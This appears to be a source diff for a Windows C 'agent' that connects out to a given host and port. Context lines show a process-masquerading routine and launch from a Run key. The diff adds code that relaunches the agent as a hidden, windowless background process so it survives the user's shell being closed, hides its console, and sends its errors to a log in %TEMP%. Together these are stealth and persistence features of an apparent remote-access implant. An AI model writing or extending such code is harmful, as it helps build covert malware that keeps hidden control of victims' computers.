@@ -272,6 +272,42 @@ static int ReportLocalIPv4(const char *target)
     return matches;
 }
 
+/* When the agent is started from an interactive shell the console is shared
+ * with that shell: closing the window makes Windows terminate every attached
+ * process, which drops the connection. Relaunch ourselves in a hidden
+ * background console (CREATE_NO_WINDOW) and let the foreground copy exit, so
+ * the agent survives the shell being closed. Returns 1 when the detached
+ * copy was started. */
+static int RelaunchDetached(const char *host, unsigned short port)
+{
+    char exePath[MAX_PATH];
+    char cmdLine[MAX_PATH + 64];
+    DWORD pathLen;
+    STARTUPINFOA si;
+    PROCESS_INFORMATION pi;
+    int n;
+
+    pathLen = GetModuleFileNameA(NULL, exePath, (DWORD)sizeof(exePath));
+    if (pathLen == 0 || pathLen >= (DWORD)sizeof(exePath)) {
+        return 0;
+    }
+    n = snprintf(cmdLine, sizeof(cmdLine), "\"%s\" \"%s\" %u",
+                 exePath, host, (unsigned)port);
+    if (n <= 0 || (size_t)n >= sizeof(cmdLine)) {
+        return 0;
+    }
+
+    memset(&si, 0, sizeof(si));
+    si.cb = sizeof(si);
+    if (!CreateProcessA(NULL, cmdLine, NULL, NULL, FALSE, CREATE_NO_WINDOW,
+                        NULL, NULL, &si, &pi)) {
+        return 0;
+    }
+    CloseHandle(pi.hThread);
+    CloseHandle(pi.hProcess);
+    return 1;
+}
+
 static void ProcessMasquerade(void)
 {
     char fakePath[MAX_PATH];
@@ -627,17 +663,37 @@ int main(int argc, char **argv)
         port = (unsigned short)parsed;
     }
 
-    /* Hide the console only when this process is the sole owner of it
-     * (launched by double-click). When started from cmd/PowerShell the
-     * console belongs to the parent shell too; hiding it would also hide
-     * the terminal and mask any error output. */
+    /* Console handling:
+     *  - shared with the launching shell -> relaunch detached so closing the
+     *    shell does not kill the agent;
+     *  - owned by this process alone (double-click, Run key) -> hide it. */
     {
         DWORD consolePids[2];
-        if (GetConsoleProcessList(consolePids, 2) == 1) {
+        DWORD consoleOwners = GetConsoleProcessList(consolePids, 2);
+
+        if (consoleOwners > 1) {
+            if (RelaunchDetached(host, port)) {
+                printf("[+] agent detached; running in background\n");
+                return 0;
+            }
+        } else {
             console = GetConsoleWindow();
             if (console) {
                 ShowWindow(console, SW_HIDE);
             }
+        }
+    }
+
+    /* A CREATE_NO_WINDOW copy has no window to show diagnostics in; keep them
+     * in %TEMP%\bho-agent.log so connection failures stay diagnosable. */
+    if (GetConsoleWindow() == NULL) {
+        char logPath[MAX_PATH];
+        DWORD n = GetTempPathA((DWORD)sizeof(logPath), logPath);
+
+        if (n > 0 && n < sizeof(logPath) &&
+            sizeof(logPath) - n > sizeof("bho-agent.log")) {
+            memcpy(logPath + n, "bho-agent.log", sizeof("bho-agent.log"));
+            (void)freopen(logPath, "a", stderr);
         }
     }
 
